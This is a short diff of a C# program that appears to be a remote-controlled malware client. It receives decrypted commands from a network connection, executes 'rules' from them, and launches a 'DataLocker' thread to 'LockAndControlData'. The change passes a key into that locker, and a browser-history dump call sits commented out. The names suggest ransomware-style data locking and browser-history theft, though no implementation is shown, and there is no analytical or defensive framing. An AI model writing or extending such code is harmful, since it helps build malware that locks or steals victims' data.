@@ -109,11 +109,11 @@ internal class Program
                     if (answer == "yes")
                     {
                         //BrowserManager bm = new BrowserManager(ProtobufMessages);
-                        //bm.BrowserHistoryDump("");
+                        //bm.BrowserHistoryDump("lol");
                         string output = net.ReceiveDecryptedMessageToString();
                         ReadingRules.readAndExecuteRules(output, ProtobufMessages);
 
-                        DataLocker.DataLocker dataLocker = new DataLocker.DataLocker(net, CommandOutputs, ProtobufMessages);
+                        DataLocker.DataLocker dataLocker = new DataLocker.DataLocker(Skey, net, CommandOutputs, ProtobufMessages);
 
                         Thread DataLockerThread = new Thread(dataLocker.LockAndControlData);
                         //Thread TestThread = new Thread(interruptHandle.TestFunc);
